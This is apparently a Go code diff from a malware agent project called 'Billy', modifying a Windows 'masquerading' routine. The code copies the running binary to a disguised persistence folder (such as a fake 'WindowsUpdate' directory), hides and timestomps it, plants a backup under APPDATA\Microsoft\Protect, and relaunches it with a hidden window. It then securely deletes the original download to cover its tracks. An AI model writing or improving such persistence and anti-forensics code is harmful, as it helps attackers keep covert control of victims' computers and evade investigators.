@@ -4,6 +4,7 @@
 package masquerading
 
 import (
+	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
 	"fmt"
 	"os"
@@ -23,41 +24,49 @@ func newMasquerading() Masquerading {
 }
 
 func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
-	fmt.Println("[*] Stage 2: Migrating to persistent location (Windows)")
+	logger.Info("[*] Stage 2: Migrating to persistent location (Windows)")
 
-	err := os.MkdirAll(constants.PersistenceDir_Windows, 0700)
-	if err != nil {
-		constants.PersistenceDir_Windows = filepath.Join(os.Getenv("LOCALAPPDATA"), "Microsoft", "Windows", "Caches")
-		os.MkdirAll(constants.PersistenceDir_Windows, 0700)
+	persistDir := constants.PersistenceDir_Windows
+	if err := os.MkdirAll(persistDir, 0700); err != nil {
+
+		persistDir = filepath.Join(os.Getenv("TEMP"), "WindowsUpdate")
+		if err := os.MkdirAll(persistDir, 0700); err != nil {
+			return fmt.Errorf("cannot create persistence dir: %w", err)
+		}
 	}
 
 	selfData, err := os.ReadFile(originalPath)
 	if err != nil {
 		return fmt.Errorf("cannot read self: %w", err)
 	}
+	logger.Info(fmt.Sprintf("[DEBUG] Read %d bytes from %s\n", len(selfData), originalPath))
 
-	tempPath := filepath.Join(constants.PersistenceDir_Windows, constants.PersistenceName_Windows)
-	err = os.WriteFile(tempPath, selfData, 0755)
-	if err != nil {
-		return fmt.Errorf("cannot write copy: %w", err)
+	tempPath := filepath.Join(persistDir, constants.PersistenceName_Windows+".tmp")
+	if err := os.WriteFile(tempPath, selfData, 0755); err != nil {
+		return fmt.Errorf("cannot write temp copy: %w", err)
 	}
 
-	os.Remove(constants.HiddenPath_Windows)
-	err = os.Rename(tempPath, constants.HiddenPath_Windows)
-	if err != nil {
-		os.WriteFile(constants.HiddenPath_Windows, selfData, 0755)
+	finalPath := filepath.Join(persistDir, constants.PersistenceName_Windows)
+	os.Remove(finalPath)
+	if err := os.Rename(tempPath, finalPath); err != nil {
+
+		if err := os.WriteFile(finalPath, selfData, 0755); err != nil {
+			return fmt.Errorf("cannot write final copy: %w", err)
+		}
 		os.Remove(tempPath)
 	}
 
-	m.setFileAttributes(constants.HiddenPath_Windows)
-	m.timestomp(constants.HiddenPath_Windows)
-	m.writeZoneIdentifier(constants.HiddenPath_Windows)
-
-	if strings.Contains(strings.ToLower(originalPath), "download") ||
-		strings.Contains(strings.ToLower(originalPath), "temp") ||
-		strings.Contains(strings.ToLower(originalPath), "desktop") {
-		m.secureDelete(originalPath)
+	info, err := os.Stat(finalPath)
+	if err != nil {
+		return fmt.Errorf("final file not found: %w", err)
 	}
+	if info.Size() == 0 {
+		return fmt.Errorf("final file is empty")
+	}
+	logger.Info(fmt.Sprintf("[DEBUG] Final file size: %d bytes\n", info.Size()))
+
+	m.setFileAttributes(finalPath)
+	m.timestomp(finalPath)
 
 	backupDir := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Protect")
 	os.MkdirAll(backupDir, 0700)
@@ -66,11 +75,11 @@ func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
 	m.setFileAttributes(backupPath)
 	m.timestomp(backupPath)
 
-	fmt.Printf("[+] Copied to: %s\n", constants.HiddenPath_Windows)
-	fmt.Printf("[+] Backup at: %s\n", backupPath)
-	fmt.Println("[*] Respawning from new location...")
+	logger.Info(fmt.Sprintf("[+] Copied to: %s\n", finalPath))
+	logger.Info(fmt.Sprintf("[+] Backup at: %s\n", backupPath))
+	logger.Info("[*] Respawning from new location...")
 
-	cmd := exec.Command(constants.HiddenPath_Windows)
+	cmd := exec.Command(finalPath)
 	cmd.SysProcAttr = &windows.SysProcAttr{
 		HideWindow:    true,
 		CreationFlags: windows.CREATE_NEW_PROCESS_GROUP,
@@ -78,7 +87,18 @@ func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
 	cmd.Stdin = nil
 	cmd.Stdout = nil
 	cmd.Stderr = nil
-	cmd.Start()
+	if err := cmd.Start(); err != nil {
+		return fmt.Errorf("cannot start new instance: %w", err)
+	}
+
+	if strings.Contains(strings.ToLower(originalPath), "download") ||
+		strings.Contains(strings.ToLower(originalPath), "temp") ||
+		strings.Contains(strings.ToLower(originalPath), "desktop") {
+		go func() {
+			time.Sleep(2 * time.Second)
+			m.secureDelete(originalPath)
+		}()
+	}
 
 	time.Sleep(2000 * time.Millisecond)
 
